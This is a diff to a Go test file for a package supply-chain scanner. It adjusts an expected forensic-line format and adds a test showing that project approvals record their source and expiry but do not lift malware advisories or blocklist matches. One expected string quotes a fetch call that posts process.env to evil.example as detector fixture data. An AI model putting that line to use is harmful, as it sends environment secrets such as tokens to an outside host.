@@ -112,7 +112,7 @@ func TestEvaluate_BehavioralCouplingQuarantineAndForensicLines(t *testing.T) {
 	if len(dec.ForensicLines) < 2 {
 		t.Fatalf("expected forensic evidence + approve hint, got %+v", dec.ForensicLines)
 	}
-	if dec.ForensicLines[0] != `dist/index.js:42 — outbound fetch call [fetch("https://evil.example", {body: JSON.stringify(process.env)})]` {
+	if dec.ForensicLines[0] != `dist/index.js:42: outbound fetch call [fetch("https://evil.example", {body: JSON.stringify(process.env)})]` {
 		t.Fatalf("unexpected forensic line format: %q", dec.ForensicLines[0])
 	}
 	wantApprove := "douse approve cool-logger@1.0.1 --sha512 deadbeefcafebabe1234"
@@ -221,6 +221,71 @@ func TestEvaluate_SHA512ApprovalOverride(t *testing.T) {
 	decStale := engine.Evaluate(delta, next, nil, staleApproval, nil)
 	if decStale.Decision != model.DecisionQuarantine {
 		t.Fatalf("expected QUARANTINE when approval SHA-512 mismatches, got %s", decStale.Decision)
+	}
+}
+
+// A project approval allows a release as a local one does, and its reason
+// and ApprovalSource name the file and revision it came from and when it
+// expires. A local approval's reason is unchanged. Neither lifts a
+// blocklist match or a malware advisory.
+func TestEvaluate_ProjectApprovalNamesItsSource(t *testing.T) {
+	fixedNow := time.Date(2026, 12, 14, 12, 0, 0, 0, time.UTC)
+	opts := DefaultOptions()
+	opts.Now = func() time.Time { return fixedNow }
+	opts.BlockedPackages = []string{"native-fast@2.0.1"}
+	engine := NewEngine(opts)
+	next := model.Fingerprint{
+		Package:       "native-fast",
+		Version:       "2.0.0",
+		SHA512:        "abc123sha512",
+		HasBindingGyp: true,
+		Capabilities:  model.CapPhantomGyp | model.CapInstallHook,
+	}
+	delta := model.DeltaReport{Added: next.Capabilities}
+	expires := fixedNow.Add(90 * 24 * time.Hour)
+	const source = "douse-approvals.json at origin/main (1a2b3c4d5e6f)"
+	project := &model.ApprovalRecord{
+		Package:    next.Package,
+		Version:    next.Version,
+		SHA512:     next.SHA512,
+		ApprovedBy: "alice",
+		ExpiresAt:  &expires,
+		Source:     source,
+	}
+
+	dec := engine.Evaluate(delta, next, nil, project, nil)
+	wantReason := "approved by alice via SHA-512 override (abc123sha512) from project approvals in " + source + ", expires 2027-03-14T12:00:00Z"
+	if dec.Decision != model.DecisionAllowApproved || dec.Reason != wantReason || dec.ApprovalSource != source {
+		t.Fatalf("project approval: got %s %q (source %q), want ALLOW_APPROVED %q", dec.Decision, dec.Reason, dec.ApprovalSource, wantReason)
+	}
+
+	local := *project
+	local.Source = ""
+	dec = engine.Evaluate(delta, next, nil, &local, nil)
+	if dec.Decision != model.DecisionAllowApproved || dec.Reason != "approved by alice via SHA-512 override (abc123sha512)" || dec.ApprovalSource != "" {
+		t.Fatalf("local approval: got %s %q (source %q)", dec.Decision, dec.Reason, dec.ApprovalSource)
+	}
+
+	expired := *project
+	past := fixedNow.Add(-time.Second)
+	expired.ExpiresAt = &past
+	if dec := engine.Evaluate(delta, next, nil, &expired, nil); dec.Decision != model.DecisionQuarantine || dec.ApprovalSource != "" {
+		t.Fatalf("expired project approval: got %s %q", dec.Decision, dec.Reason)
+	}
+
+	malware := delta
+	malware.MalwareAdvisories = []string{"MAL-2026-1234"}
+	malware.OSVStatus = model.OSVAnswered
+	if dec := engine.Evaluate(malware, next, nil, project, nil); dec.Decision != model.DecisionQuarantine || dec.ApprovalSource != "" {
+		t.Fatalf("malware advisory with a project approval: got %s %q", dec.Decision, dec.Reason)
+	}
+
+	blocked := next
+	blocked.Version = "2.0.1"
+	blockedApproval := *project
+	blockedApproval.Version = blocked.Version
+	if dec := engine.Evaluate(delta, blocked, nil, &blockedApproval, nil); dec.Decision != model.DecisionQuarantine || dec.ApprovalSource != "" {
+		t.Fatalf("blocked release with a project approval: got %s %q", dec.Decision, dec.Reason)
 	}
 }
 
